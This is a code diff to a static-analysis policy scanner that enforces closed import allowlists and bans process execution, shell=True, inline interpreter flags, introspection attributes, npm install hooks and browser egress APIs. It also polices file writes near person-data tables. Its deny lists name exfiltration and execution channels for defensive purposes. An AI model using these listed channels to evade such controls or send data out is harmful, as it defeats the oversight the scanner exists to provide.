@@ -83,6 +83,7 @@ import json
 import os
 import pathlib
 import re
+import shlex
 import shutil
 import subprocess
 import sys
@@ -472,12 +473,122 @@ BANNED_WILDCARD_IMPORT_MODULES: frozenset[str] = frozenset({
 OS_EXEC_FUNCS: frozenset[str] = frozenset({
     "system",
     "popen",
+    "fork",
+    "forkpty",
     "posix_spawn",
     "posix_spawnp",
     "execl", "execle", "execlp", "execlpe",
     "execv", "execve", "execvp", "execvpe",
     "spawnl", "spawnle", "spawnlp", "spawnlpe",
     "spawnv", "spawnve", "spawnvp", "spawnvpe",
+})
+
+#: Closed positive top-level import allowlist for shipped non-test `packages/`.
+#: Sensitive modules (`subprocess`, `socket`, `http`, `urllib`, `shutil`,
+#: `sqlite3`, `tempfile`, `importlib`) are gated per-file below — anything NOT
+#: in this set or the per-file map fails closed automatically (covering every ML,
+#: telemetry, dynamic-loader, native-FFI, pickle/marshal, or network library).
+ALLOWED_PACKAGES_TOPLEVEL_IMPORTS: frozenset[str] = frozenset({
+    "__future__", "argparse", "base64", "collections", "contextlib", "copy",
+    "dataclasses", "datetime", "enum", "fastapi", "fcntl", "functools",
+    "hashlib", "hmac", "html", "ipaddress", "json", "logging", "math", "os",
+    "packages", "pathlib", "psycopg", "pydantic", "re", "secrets", "signal",
+    "starlette", "stat", "sys", "threading", "time", "types", "typing",
+    "unicodedata", "uuid", "zoneinfo",
+})
+
+#: Closed per-file allowlist for sensitive top-level modules in `packages/`.
+ALLOWED_PACKAGES_SENSITIVE_IMPORTS: dict[str, frozenset[str]] = {
+    "subprocess": frozenset({
+        "packages/spine/proof/tsa.py",
+        "packages/spine/proof/verify.py",
+        "packages/spine/store/anchor.py",
+        "packages/spine/worker.py",
+    }),
+    "socket": frozenset({
+        "packages/spine/understand/client.py",
+        "packages/spine/notify/wire_transport.py",
+        "packages/spine/operations/alert_port.py",
+    }),
+    "http": frozenset({
+        "packages/spine/api/app.py",          # HTTPStatus enum only
+        "packages/spine/understand/client.py",
+    }),
+    "urllib": frozenset({
+        "packages/spine/api/app.py",          # parse_qs + parse_http_list only
+        "packages/spine/api/ask_door.py",     # urllib.parse only
+        "packages/spine/api/oidc.py",
+        "packages/spine/notify/twilio_shape.py",  # urllib.parse only
+        "packages/spine/proof/tsa.py",
+    }),
+    "shutil": frozenset({"packages/spine/proof/tsa.py"}),
+    "sqlite3": frozenset({
+        "packages/spine/operations/beat_watch.py",
+        "packages/spine/triage/handoff_fake.py",
+    }),
+    "tempfile": frozenset({
+        "packages/spine/proof/tsa.py",
+        "packages/spine/proof/verify.py",
+        "packages/spine/store/anchor.py",
+        "packages/spine/worker.py",
+    }),
+}
+
+#: Closed positive top-level import allowlist for `evals/`.
+ALLOWED_EVALS_TOPLEVEL_IMPORTS: frozenset[str] = frozenset({
+    "__future__", "argparse", "ast", "collections", "concurrent", "contextlib",
+    "dataclasses", "datetime", "decimal", "evals", "fcntl", "fractions",
+    "functools", "hashlib", "json", "math", "os", "packages", "pathlib",
+    "psycopg", "pydantic", "re", "shlex", "signal", "stat", "statistics",
+    "sys", "threading", "time", "types", "typing", "unicodedata", "uuid",
+})
+
+#: Closed per-file allowlist for sensitive top-level modules in `evals/`.
+ALLOWED_EVALS_SENSITIVE_IMPORTS: dict[str, frozenset[str]] = {
+    "subprocess": frozenset({
+        "evals/run_evals.py",
+        "evals/statespec_shards.py",
+        "evals/tranche/canary62.py",
+    }),
+    "urllib": frozenset({"evals/tranche/canary62.py"}),
+    "importlib": frozenset({
+        "evals/tranche/honesty.py",
+        "evals/tranche/run_tranche.py",
+    }),
+    "tempfile": frozenset({"evals/tranche/checkpoint.py"}),
+}
+
+#: Unconditionally banned runtime introspection / code-synthesis / frame-access attrs.
+BANNED_RUNTIME_INTROSPECTION_ATTRS: frozenset[str] = frozenset({
+    "_getframe", "_current_frames", "currentframe", "f_builtins",
+    "get_objects", "FunctionType", "CodeType",
+    "__subclasses__", "__globals__", "__builtins__", "__code__", "__loader__", "__spec__",
+    "breakpoint",
+    "getoutput", "getstatusoutput",
+    "FileHandler", "RotatingFileHandler", "TimedRotatingFileHandler", "WatchedFileHandler",
+})
+
+#: Package-parent modules that must never be imported as bare parents (prevents
+#: transitive `from packages.spine import api; api.oidc._fetch(...)`).
+BANNED_PACKAGE_PARENT_IMPORTS: frozenset[str] = frozenset({
+    "packages.spine.api",
+    "packages.spine.proof",
+    "packages.spine.understand",
+    "packages.spine.notify",
+})
+
+#: Closed positive allowlist of bare npm packages `web/src/` may import (matches
+#: `web/package.json` runtime `dependencies`).
+ALLOWED_WEB_IMPORTS: frozenset[str] = frozenset({
+    "react",
+    "react-dom",
+    "@tanstack/react-router",
+})
+
+#: Closed positive allowlist of `"scripts"` keys in `web/package.json` (bans
+#: lifecycle hooks like `preinstall`/`install`/`postinstall`/`prepare`).
+ALLOWED_WEB_SCRIPT_KEYS: frozenset[str] = frozenset({
+    "dev", "build", "preview", "test",
 })
 
 ALLOWED_SPINE_OUTBOUND_MODULES: dict[str, frozenset[str]] = {
@@ -968,20 +1079,28 @@ def _is_audited_worker_ca_pin_write(
     relpath: str,
     node: ast.Call,
     enclosing_fn: ast.FunctionDef | ast.AsyncFunctionDef | None,
+    env: dict[str, set[str]],
 ) -> bool:
-    """Strict function-scoped pin for `packages/spine/worker.py`'s TSA `pin.crt` write.
+    """Closed AST-shape allowlist for `packages/spine/worker.py`'s TSA `pin.crt` write.
 
-    Fails closed if:
-      * `pinned` is a function parameter (shadowing attack),
-      * any `Assign` or `AnnAssign` to `pinned` inside the enclosing function is
-        not `os.path.join(<var>, "pin.crt")`,
-      * no such assignment exists in the enclosing function, or
-      * the enclosing function queries any `PERSON_DATA_TABLES`.
+    Permits `open(pinned, "wb")` ONLY inside `_checkpoint_over` or `sign`, when:
+      * `pinned` is NOT a parameter and has ZERO `NamedExpr`/`For`/`AsyncFor`/
+        `comprehension`/`With`/`ExceptHandler`/`AnnAssign` bindings anywhere in
+        the enclosing function,
+      * `pinned` is assigned EXACTLY ONCE via `pinned = os.path.join(<var>, "pin.crt")`
+        where `<var>` is bound by `with tempfile.TemporaryDirectory() as <var>:`,
+      * ZERO resolved string expressions inside `enclosing_fn` reference any
+        `PERSON_DATA_TABLES`, and
+      * every `cur.execute(...)` inside `enclosing_fn` uses a static SQL string
+        referencing ZERO `PERSON_DATA_TABLES`.
     """
     if relpath != "packages/spine/worker.py" or enclosing_fn is None:
         return False
+    if enclosing_fn.name not in ("_checkpoint_over", "sign"):
+        return False
     if not node.args or not isinstance(node.args[0], ast.Name) or node.args[0].id != "pinned":
         return False
+
     param_names = {
         a.arg for a in (
             enclosing_fn.args.posonlyargs
@@ -996,22 +1115,55 @@ def _is_audited_worker_ca_pin_write(
     if "pinned" in param_names:
         return False
 
+    def _binds_pinned(target: ast.AST | None) -> bool:
+        if target is None:
+            return False
+        return any(isinstance(n, ast.Name) and n.id == "pinned" for n in ast.walk(target))
+
+    tempdir_vars: set[str] = set()
     pin_exprs: list[str] = []
     for n in ast.walk(enclosing_fn):
-        if isinstance(n, ast.Constant) and isinstance(n.value, str):
-            low = n.value.lower()
-            if any(tbl in low for tbl in PERSON_DATA_TABLES):
-                return False
+        # Forbid ANY non-Assign binding of `pinned` (`:=`, `for`, `with as`, `except as`, `AnnAssign`)
+        if isinstance(n, ast.NamedExpr) and _binds_pinned(n.target):
+            return False
+        if isinstance(n, (ast.For, ast.AsyncFor)) and _binds_pinned(n.target):
+            return False
+        if isinstance(n, ast.comprehension) and _binds_pinned(n.target):
+            return False
+        if isinstance(n, ast.ExceptHandler) and n.name == "pinned":
+            return False
+        if isinstance(n, ast.AnnAssign) and _binds_pinned(n.target):
+            return False
+        if isinstance(n, (ast.With, ast.AsyncWith)):
+            for item in n.items:
+                if _binds_pinned(item.optional_vars):
+                    return False
+                if (isinstance(item.context_expr, ast.Call)
+                        and _dotted_name(item.context_expr.func) == "tempfile.TemporaryDirectory"
+                        and isinstance(item.optional_vars, ast.Name)):
+                    tempdir_vars.add(item.optional_vars.id)
         if isinstance(n, ast.Assign):
             for t in n.targets:
-                if isinstance(t, ast.Name) and t.id == "pinned":
-                    pin_exprs.append(ast.unparse(n.value))
-        elif isinstance(n, ast.AnnAssign) and isinstance(n.target, ast.Name) and n.target.id == "pinned":
-            pin_exprs.append(ast.unparse(n.value) if n.value is not None else "<uninitialized>")
-    return bool(pin_exprs) and all(
-        re.fullmatch(r"""os\.path\.join\(\w+,\s*['"]pin\.crt['"]\)""", expr) is not None
-        for expr in pin_exprs
-    )
+                if _binds_pinned(t):
+                    if isinstance(t, ast.Name) and t.id == "pinned":
+                        pin_exprs.append(ast.unparse(n.value))
+                    else:
+                        return False
+        # Check every resolved string inside `enclosing_fn` for person-data tables
+        if isinstance(n, (ast.Constant, ast.BinOp, ast.JoinedStr, ast.Name)):
+            for s in _resolve_strings(n, env):
+                low = s.lower()
+                if any(tbl in low for tbl in PERSON_DATA_TABLES):
+                    return False
+        # Require every SQL execute inside `enclosing_fn` to be a static SQL string
+        if isinstance(n, ast.Call) and isinstance(n.func, ast.Attribute) and n.func.attr == "execute":
+            if not n.args or not _resolve_strings(n.args[0], env):
+                return False
+
+    if len(pin_exprs) != 1:
+        return False
+    m = re.fullmatch(r"""os\.path\.join\((\w+),\s*['"]pin\.crt['"]\)""", pin_exprs[0])
+    return m is not None and m.group(1) in tempdir_vars
 
 
 def _walk_rhs_values(node: ast.AST) -> list[ast.AST]:
@@ -1077,6 +1229,8 @@ def scan_python_source(
     source: str,
     relpath: str,
     *,
+    allowed_top_level: frozenset[str] | None = None,
+    allowed_sensitive: dict[str, frozenset[str]] | None = None,
     allowed_outbound: dict[str, frozenset[str]] | None = None,
     check_dataset_exports: bool = True,
     enforce_model_call_seams: bool = True,
@@ -1142,12 +1296,29 @@ def scan_python_source(
     allowed_specs_here = (allowed_spec_from_file or {}).get(relpath, frozenset())
     allowed_lits_here = (allowed_dataset_literals or {}).get(relpath, frozenset())
 
-    # Pass 1: imports + person-data table references across ALL resolved strings (P0-5).
+    # Pass 1: closed positive import allowlist + person-data table references across ALL resolved strings.
+    def _check_positive_import(top: str, full: str, lineno: int) -> None:
+        if allowed_top_level is None:
+            return
+        if top in allowed_top_level:
+            return
+        sens_files = (allowed_sensitive or {}).get(top)
+        if sens_files is not None and relpath in sens_files:
+            return
+        findings.append(
+            f"{relpath}:{lineno}: unallowlisted top-level import `{full}` "
+            f"(not in closed positive allowlist for this module)")
+
     for node in ast.walk(tree):
         if isinstance(node, ast.Import):
             for alias in node.names:
                 mod = alias.name
-                asname = alias.asname or mod.split(".")[0]
+                top = mod.split(".", 1)[0]
+                _check_positive_import(top, mod, node.lineno)
+                if mod in BANNED_PACKAGE_PARENT_IMPORTS:
+                    findings.append(
+                        f"{relpath}:{node.lineno}: bare package-parent import `{mod}` forbidden (import leaf module directly)")
+                asname = alias.asname or top
                 if mod == "importlib":
                     importlib_aliases.add(asname)
                 elif mod == "importlib.util":
@@ -1214,6 +1385,16 @@ def scan_python_source(
         elif isinstance(node, ast.ImportFrom):
             resolved_mod = _resolve_relative_module(relpath, node.module, node.level)
             names = [a.name for a in node.names]
+            if node.level == 0 and resolved_mod:
+                _check_positive_import(resolved_mod.split(".", 1)[0], resolved_mod, node.lineno)
+            if resolved_mod == "packages.spine":
+                for a in node.names:
+                    if f"packages.spine.{a.name}" in BANNED_PACKAGE_PARENT_IMPORTS:
+                        findings.append(
+                            f"{relpath}:{node.lineno}: bare package-parent import `from packages.spine import {a.name}` forbidden")
+            if resolved_mod in BANNED_PACKAGE_PARENT_IMPORTS and "*" in names:
+                findings.append(
+                    f"{relpath}:{node.lineno}: wildcard import from `{resolved_mod}` forbidden")
             if "*" in names and resolved_mod in BANNED_WILDCARD_IMPORT_MODULES:
                 findings.append(
                     f"{relpath}:{node.lineno}: wildcard import `from {resolved_mod} import *` fails closed")
@@ -1353,8 +1534,10 @@ def scan_python_source(
             if net is not None:
                 network_imports_found.add(net)
 
-        elif isinstance(node, (ast.Constant, ast.BinOp, ast.JoinedStr, ast.Call)):
+        elif isinstance(node, (ast.Constant, ast.BinOp, ast.JoinedStr, ast.Call, ast.Name)):
             if isinstance(node, ast.Constant) and id(node) in doc_ids:
+                continue
+            if isinstance(node, ast.Name) and node.id not in env:
                 continue
             if isinstance(node, ast.BinOp) and not isinstance(node.op, (ast.Add, ast.Mod)):
                 continue
@@ -1420,6 +1603,12 @@ def scan_python_source(
                     if chain and any(chain.startswith(f"{a}.") for a in oidc_aliases | {"oidc"}):
                         findings.append(
                             f"{relpath}:{node.lineno}: unallowlisted private OIDC reference `{chain}`")
+                if attr == "oidc" and relpath not in ALLOWED_OIDC_MODULES:
+                    findings.append(
+                        f"{relpath}:{node.lineno}: unallowlisted transitive `.oidc` attribute access (`{chain}`)")
+                if attr == "tsa" and relpath not in ALLOWED_TSA_MODULES:
+                    findings.append(
+                        f"{relpath}:{node.lineno}: unallowlisted transitive `.tsa` attribute access (`{chain}`)")
                 if attr == "stamp" and relpath not in ALLOWED_TSA_MODULES:
                     if chain and any(chain.startswith(f"{a}.") for a in tsa_aliases | {"tsa"}):
                         findings.append(
@@ -1436,6 +1625,9 @@ def scan_python_source(
             if attr in BANNED_LOGGING_NET_HANDLERS and allowed_outbound is not None:
                 findings.append(
                     f"{relpath}:{node.lineno}: unallowlisted network logging handler `{chain or attr}`")
+            if attr in BANNED_RUNTIME_INTROSPECTION_ATTRS:
+                findings.append(
+                    f"{relpath}:{node.lineno}: forbidden runtime introspection/file-handler attribute `{chain or attr}`")
             if chain:
                 low_chain = chain.lower()
                 for banned_chain in BANNED_ATTR_CHAINS:
@@ -1727,37 +1919,61 @@ def scan_python_source(
                             findings.append(
                                 f"{relpath}:{node.lineno}: training upload kwarg `purpose={p_val!r}`")
 
-            # Shell HTTP & inline `python -c` invocations
+            # Shell HTTP, `os.system`/`os.popen`/`os.exec*`/`os.spawn*`, `shell=True`,
+            # `getoutput`, `-c*`, `-m`, and closed-allowlist `openssl`-only subprocesses in `packages/`
+            is_os_exec = (
+                callee in os_exec_aliases
+                or any(callee == f"{a}.{fn}" for a in os_aliases for fn in OS_EXEC_FUNCS)
+            )
+            if is_os_exec:
+                findings.append(
+                    f"{relpath}:{node.lineno}: forbidden process execution call `{callee}(...)`")
             is_subproc = (
                 callee in subprocess_aliases
                 or any(callee.startswith(f"{a}.") for a in subprocess_aliases)
-                or callee in os_exec_aliases
-                or any(callee == f"{a}.{fn}" for a in os_aliases for fn in OS_EXEC_FUNCS)
             )
             if is_subproc and allowed_outbound is not None:
+                if callee_leaf in ("getoutput", "getstatusoutput"):
+                    findings.append(
+                        f"{relpath}:{node.lineno}: forbidden shell subprocess call `{callee}(...)`")
+                for kw in node.keywords:
+                    if kw.arg == "shell" and _is_truthy_store_value(kw.value, env):
+                        findings.append(
+                            f"{relpath}:{node.lineno}: `shell=True` in `{callee}(...)` fails closed")
+                    if kw.arg == "executable":
+                        findings.append(
+                            f"{relpath}:{node.lineno}: `executable=` override in `{callee}(...)` fails closed")
                 cmd_nodes: list[ast.AST] = list(node.args)
                 for kw in node.keywords:
                     if kw.arg == "args":
                         cmd_nodes.append(kw.value)
                 for cnode in cmd_nodes:
+                    is_openssl = False
+                    if isinstance(cnode, (ast.List, ast.Tuple)) and cnode.elts:
+                        head_name = _dotted_name(cnode.elts[0]) or ""
+                        head_strs = _resolve_strings(cnode.elts[0], env)
+                        is_openssl = head_name == "OPENSSL" or (
+                            bool(head_strs) and all(pathlib.PurePosixPath(s).name == "openssl" for s in head_strs)
+                        )
                     toks = _shell_tokens_from_expr(cnode, env)
                     for tok in toks:
                         base_bin = pathlib.PurePosixPath(tok).name.lower()
                         if base_bin in SHELL_HTTP_BINARIES:
                             findings.append(
                                 f"{relpath}:{node.lineno}: shell outbound HTTP invocation `{tok}` via `{callee}`")
-                    # Flag `subprocess.run([sys.executable, "-c", ...])` / `python -c` in production packages/
-                    if forbid_test_imports and "-c" in toks:
-                        if isinstance(cnode, (ast.List, ast.Tuple)) and cnode.elts:
-                            head_name = _dotted_name(cnode.elts[0]) or ""
-                            head_strs = _resolve_strings(cnode.elts[0], env)
-                            is_py_exec = (
-                                head_name.endswith(".executable")
-                                or any(re.match(r"^python(?:\d+(?:\.\d+)*)?$", pathlib.PurePosixPath(s).name.lower()) for s in head_strs)
-                            )
-                            if is_py_exec:
+                        if not is_openssl and tok.startswith("-c") and len(tok) >= 2:
+                            findings.append(
+                                f"{relpath}:{node.lineno}: inline `-c` subprocess flag `{tok[:40]}` fails closed")
+                        if forbid_test_imports and tok.startswith("-m") and (len(tok) == 2 or tok.startswith("-m")):
+                            if tok == "-m" or tok.startswith("-mhttp") or tok.startswith("-murllib"):
                                 findings.append(
-                                    f"{relpath}:{node.lineno}: inline `python -c` subprocess execution fails closed")
+                                    f"{relpath}:{node.lineno}: `-m` subprocess module flag `{tok[:40]}` fails closed")
+                    # Closed positive allowlist in shipped `packages/`: only `openssl` invocations permitted!
+                    if forbid_test_imports and callee_leaf in ("run", "Popen", "call", "check_call", "check_output"):
+                        if not is_openssl:
+                            findings.append(
+                                f"{relpath}:{node.lineno}: unallowlisted subprocess binary in `packages/` "
+                                f"(only `openssl` list invocations are permitted)")
 
             # `dict.setdefault("store", True)` / `dict.setdefault("X-OpenAI-Data-Sharing", ...)`
             if isinstance(node.func, ast.Attribute) and node.func.attr == "setdefault" and len(node.args) >= 1:
@@ -1766,7 +1982,8 @@ def scan_python_source(
                     _check_kv_pair(k_str, v_node, env, relpath, node.lineno, findings)
 
             # Invariant D: file-write & archive/db sinks in modules referencing PERSON_DATA_TABLES
-            if check_dataset_exports and person_tables_referenced:
+            # OR inside any function that also executes dynamic/non-static SQL!
+            if check_dataset_exports:
                 is_builtin_open = (
                     (isinstance(node.func, ast.Name) and node.func.id in ({"open"} | io_open_aliases))
                     or (isinstance(node.func, ast.Attribute)
@@ -1808,6 +2025,9 @@ def scan_python_source(
                 )
                 is_sqlite = any(callee == f"{m}.connect" for m in sqlite3_aliases)
                 is_path_write = isinstance(node.func, ast.Attribute) and node.func.attr in ("write_text", "write_bytes")
+                is_log_file_handler = callee_leaf in (
+                    "FileHandler", "RotatingFileHandler", "TimedRotatingFileHandler", "WatchedFileHandler"
+                )
 
                 write_triggered = (
                     (is_builtin_open and _is_write_open_mode(node, env, mode_pos_index=1))
@@ -1819,13 +2039,26 @@ def scan_python_source(
                     or is_named_tmp
                     or is_sqlite
                     or is_path_write
+                    or is_log_file_handler
                 )
-                if write_triggered and not (
-                    is_builtin_open and _is_audited_worker_ca_pin_write(relpath, node, enclosing_fns.get(id(node)))
-                ):
-                    findings.append(
-                        f"{relpath}:{node.lineno}: file/archive/db write `{callee}(...)` in module referencing "
-                        f"person-data tables {sorted(person_tables_referenced)}")
+                if write_triggered:
+                    fn_node = enclosing_fns.get(id(node))
+                    fn_has_dynamic_sql = fn_node is not None and any(
+                        isinstance(c, ast.Call)
+                        and isinstance(c.func, ast.Attribute)
+                        and c.func.attr == "execute"
+                        and (not c.args or not _resolve_strings(c.args[0], env))
+                        for c in ast.walk(fn_node)
+                    )
+                    if (person_tables_referenced or fn_has_dynamic_sql) and not (
+                        is_builtin_open and _is_audited_worker_ca_pin_write(relpath, node, fn_node, env)
+                    ):
+                        reason = (
+                            f"person-data tables {sorted(person_tables_referenced)}"
+                            if person_tables_referenced else "non-static SQL in the same function"
+                        )
+                        findings.append(
+                            f"{relpath}:{node.lineno}: file/archive/db write `{callee}(...)` in module with {reason}")
 
         # 2d-bis. Subscript lookup of dynamic-import/exec/model-call symbols & `sys.modules[...]`
         if isinstance(node, ast.Subscript):
@@ -1955,7 +2188,15 @@ const BANNED_JS_HOSTS = JSON.parse(process.argv[3]);
 const BANNED_TRAINING_KEYS = new Set(JSON.parse(process.argv[4]));
 const BANNED_TRAINING_HEADERS = new Set(JSON.parse(process.argv[5]));
 const BANNED_PURPOSE_VALUES = new Set(JSON.parse(process.argv[6]));
-const BANNED_TRANSPORTS = new Set(['sendBeacon', 'XMLHttpRequest', 'WebSocket', 'EventSource']);
+const ALLOWED_WEB_IMPORTS = new Set(JSON.parse(process.argv[7]));
+const BANNED_TRANSPORTS = new Set([
+  'sendBeacon', 'XMLHttpRequest', 'WebSocket', 'EventSource',
+  'RTCPeerConnection', 'webkitRTCPeerConnection', 'mozRTCPeerConnection',
+  'Worker', 'SharedWorker', 'serviceWorker', 'eval', 'Function',
+]);
+const BANNED_ELEMENT_ACCESS_OBJECTS = new Set([
+  'window', 'globalThis', 'self', 'navigator', 'document', 'JSON', 'Object', 'Reflect',
+]);
 
 const BANNED_ENDPOINT_RES = [
   ['fine-tuning endpoint', /(?:^|\/|\b)v\d+\/fine[_-]tun(?:ing|es?)\b|(?:^|\/)fine[_-]tun(?:ing|es?)(?:\/|\b)|\bfine[_-]tun(?:ing|es?)\/(?:jobs|models)\b|(?:^|\/)finetun(?:e|ing)\b/i],
@@ -1989,7 +2230,7 @@ function cap(set) {
   return new Set(Array.from(set).sort().slice(0, 32));
 }
 
-function resolveStrings(node, env) {
+function resolveStrings(node, env, arrayEnv) {
   node = unwrap(node);
   if (!node) return new Set();
   if (ts.isStringLiteral(node) || ts.isNoSubstitutionTemplateLiteral(node)) {
@@ -2001,7 +2242,7 @@ function resolveStrings(node, env) {
   if (ts.isTemplateExpression(node)) {
     let acc = [node.head.text];
     for (const span of node.templateSpans) {
-      const vals = Array.from(resolveStrings(span.expression, env));
+      const vals = Array.from(resolveStrings(span.expression, env, arrayEnv));
       const pieces = vals.length ? vals : ['{}'];
       const next = [];
       for (const a of acc) {
@@ -2016,8 +2257,8 @@ function resolveStrings(node, env) {
     return new Set(acc);
   }
   if (ts.isBinaryExpression(node) && node.operatorToken.kind === ts.SyntaxKind.PlusToken) {
-    const lefts = resolveStrings(node.left, env);
-    const rights = resolveStrings(node.right, env);
+    const lefts = resolveStrings(node.left, env, arrayEnv);
+    const rights = resolveStrings(node.right, env, arrayEnv);
     const out = new Set();
     if (lefts.size && rights.size) {
       for (const l of lefts) for (const r of rights) out.add(l + r);
@@ -2031,10 +2272,10 @@ function resolveStrings(node, env) {
   if (ts.isCallExpression(node) && ts.isPropertyAccessExpression(node.expression)) {
     const method = node.expression.name.text;
     if (method === 'concat') {
-      let acc = Array.from(resolveStrings(node.expression.expression, env));
+      let acc = Array.from(resolveStrings(node.expression.expression, env, arrayEnv));
       if (!acc.length) return new Set();
       for (const arg of node.arguments) {
-        const vals = Array.from(resolveStrings(arg, env));
+        const vals = Array.from(resolveStrings(arg, env, arrayEnv));
         const pieces = vals.length ? vals : ['{}'];
         const next = [];
         for (const a of acc) for (const p of pieces) if (next.length < 32) next.push(a + p);
@@ -2042,12 +2283,17 @@ function resolveStrings(node, env) {
       }
       return new Set(acc);
     }
-    if (method === 'join' && ts.isArrayLiteralExpression(unwrap(node.expression.expression))) {
-      const arr = unwrap(node.expression.expression);
-      const sepVals = node.arguments.length ? Array.from(resolveStrings(node.arguments[0], env)) : [','];
+    if (method === 'join') {
+      const recv = unwrap(node.expression.expression);
+      const sepVals = node.arguments.length ? Array.from(resolveStrings(node.arguments[0], env, arrayEnv)) : [','];
       if (!sepVals.length) return new Set();
-      const elemSets = arr.elements.map((e) => Array.from(resolveStrings(e, env)));
-      if (elemSets.every((s) => s.length)) {
+      let elemSets = null;
+      if (ts.isArrayLiteralExpression(recv)) {
+        elemSets = recv.elements.map((e) => Array.from(resolveStrings(e, env, arrayEnv)));
+      } else if (ts.isIdentifier(recv) && arrayEnv && arrayEnv.has(recv.text)) {
+        elemSets = arrayEnv.get(recv.text);
+      }
+      if (elemSets && elemSets.length && elemSets.every((s) => s.length)) {
         let combos = [[]];
         for (const es of elemSets) {
           const next = [];
@@ -2060,9 +2306,9 @@ function resolveStrings(node, env) {
       }
     }
     if (method === 'replace' && node.arguments.length >= 2) {
-      const bases = resolveStrings(node.expression.expression, env);
-      const olds = resolveStrings(node.arguments[0], env);
-      const news = resolveStrings(node.arguments[1], env);
+      const bases = resolveStrings(node.expression.expression, env, arrayEnv);
+      const olds = resolveStrings(node.arguments[0], env, arrayEnv);
+      const news = resolveStrings(node.arguments[1], env, arrayEnv);
       const out = new Set();
       for (const b of bases) for (const o of olds) for (const n of news) out.add(b.replace(o, n));
       return cap(out);
@@ -2090,7 +2336,7 @@ function resolveStrings(node, env) {
     ) {
       if (node.arguments.length) {
         const out = new Set();
-        for (const s of resolveStrings(node.arguments[0], env)) {
+        for (const s of resolveStrings(node.arguments[0], env, arrayEnv)) {
           try { out.add(Buffer.from(s, 'base64').toString('utf8')); } catch (_) {}
         }
         return cap(out);
@@ -2123,14 +2369,21 @@ function lineOf(sf, node) {
 }
 
 function checkPackage(spec, relpath, line, findings) {
-  const low = spec.trim().toLowerCase();
+  const trimmed = spec.trim();
+  const low = trimmed.toLowerCase();
   for (const banned of BANNED_JS_PACKAGES) {
     if (low === banned || low.startsWith(banned + '/')) {
       findings.push(`${relpath}:${line}: banned ML/telemetry/LLM frontend import \`${spec}\``);
     }
   }
-  if (EXTERNAL_URL_RE.test(spec) || PROTO_REL_URL_RE.test(spec)) {
+  if (EXTERNAL_URL_RE.test(trimmed) || PROTO_REL_URL_RE.test(trimmed)) {
     findings.push(`${relpath}:${line}: external module specifier \`${spec}\``);
+  }
+  if (!trimmed.startsWith('./') && !trimmed.startsWith('../')) {
+    const allowed = Array.from(ALLOWED_WEB_IMPORTS).some((p) => trimmed === p || trimmed.startsWith(p + '/'));
+    if (!allowed) {
+      findings.push(`${relpath}:${line}: unallowlisted frontend module import \`${spec}\``);
+    }
   }
 }
 
@@ -2199,8 +2452,9 @@ function scanSource(source, relpath) {
     }
   }
 
-  // Pass 1: multi-value string environment
+  // Pass 1: multi-value string + string-array environment
   const env = new Map();
+  const arrayEnv = new Map();
   function addEnv(name, vals) {
     if (!vals.size) return false;
     let b = env.get(name);
@@ -2210,16 +2464,27 @@ function scanSource(source, relpath) {
     if (b.size > 32) env.set(name, cap(b));
     return env.get(name).size !== before;
   }
+  function recordArray(name, initNode) {
+    const u = unwrap(initNode);
+    if (u && ts.isArrayLiteralExpression(u)) {
+      const elemSets = u.elements.map((e) => Array.from(resolveStrings(e, env, arrayEnv)));
+      if (elemSets.length && elemSets.every((s) => s.length)) {
+        arrayEnv.set(name, elemSets);
+      }
+    }
+  }
   for (let pass = 0; pass < 3; pass++) {
     let changed = false;
     (function walkEnv(n) {
       if (ts.isVariableDeclaration(n) && ts.isIdentifier(n.name) && n.initializer) {
-        changed = addEnv(n.name.text, resolveStrings(n.initializer, env)) || changed;
+        recordArray(n.name.text, n.initializer);
+        changed = addEnv(n.name.text, resolveStrings(n.initializer, env, arrayEnv)) || changed;
       } else if (ts.isBinaryExpression(n) && ts.isIdentifier(n.left)) {
         if (n.operatorToken.kind === ts.SyntaxKind.EqualsToken) {
-          changed = addEnv(n.left.text, resolveStrings(n.right, env)) || changed;
+          recordArray(n.left.text, n.right);
+          changed = addEnv(n.left.text, resolveStrings(n.right, env, arrayEnv)) || changed;
         } else if (n.operatorToken.kind === ts.SyntaxKind.PlusEqualsToken) {
-          const rhs = resolveStrings(n.right, env);
+          const rhs = resolveStrings(n.right, env, arrayEnv);
           if (rhs.size) {
             const prev = env.get(n.left.text) || new Set();
             const comb = new Set(rhs);
@@ -2318,15 +2583,31 @@ function scanSource(source, relpath) {
       }
     }
 
-    // Identifier / PropertyAccess / ElementAccess for banned browser transports
+    // Identifier / PropertyAccess / ElementAccess for banned browser transports & dynamic deserializers
     if (ts.isIdentifier(node) && BANNED_TRANSPORTS.has(node.text)) {
-      // Skip type-only references? Fail closed even on runtime refs.
-      findings.push(`${relpath}:${lineOf(sf, node)}: unallowlisted browser egress API \`${node.text}\``);
+      findings.push(`${relpath}:${lineOf(sf, node)}: unallowlisted browser egress/exec API \`${node.text}\``);
+    }
+    if (ts.isPropertyAccessExpression(node)) {
+      const recv = unwrap(node.expression);
+      const prop = node.name.text;
+      if (ts.isIdentifier(recv)) {
+        if (recv.text === 'JSON' && prop === 'parse') {
+          findings.push(`${relpath}:${lineOf(sf, node)}: \`JSON.parse\` reference forbidden in browser code`);
+        } else if (recv.text === 'Object' && prop === 'fromEntries') {
+          findings.push(`${relpath}:${lineOf(sf, node)}: \`Object.fromEntries\` reference forbidden in browser code`);
+        } else if (recv.text === 'Reflect') {
+          findings.push(`${relpath}:${lineOf(sf, node)}: \`Reflect.${prop}\` reflection forbidden in browser code`);
+        }
+      }
     }
     if (ts.isElementAccessExpression(node) && node.argumentExpression) {
-      for (const k of resolveStrings(node.argumentExpression, env)) {
-        if (BANNED_TRANSPORTS.has(k) || k === 'Image') {
-          findings.push(`${relpath}:${lineOf(sf, node)}: bracket lookup of unallowlisted browser egress API \`${k}\``);
+      const recv = unwrap(node.expression);
+      if (ts.isIdentifier(recv) && BANNED_ELEMENT_ACCESS_OBJECTS.has(recv.text)) {
+        findings.push(`${relpath}:${lineOf(sf, node)}: dynamic bracket access on \`${recv.text}\` fails closed`);
+      }
+      for (const k of resolveStrings(node.argumentExpression, env, arrayEnv)) {
+        if (BANNED_TRANSPORTS.has(k) || k === 'Image' || k === 'parse' || k === 'fromEntries') {
+          findings.push(`${relpath}:${lineOf(sf, node)}: bracket lookup of unallowlisted browser API \`${k}\``);
         }
       }
     }
@@ -2380,7 +2661,7 @@ function scanSource(source, relpath) {
       ))
     ) {
       const line = lineOf(sf, node);
-      for (const resolved of resolveStrings(node, env)) {
+      for (const resolved of resolveStrings(node, env, arrayEnv)) {
         if (!resolved) continue;
         const low = resolved.toLowerCase();
         for (const [label, pat] of BANNED_ENDPOINT_RES) {
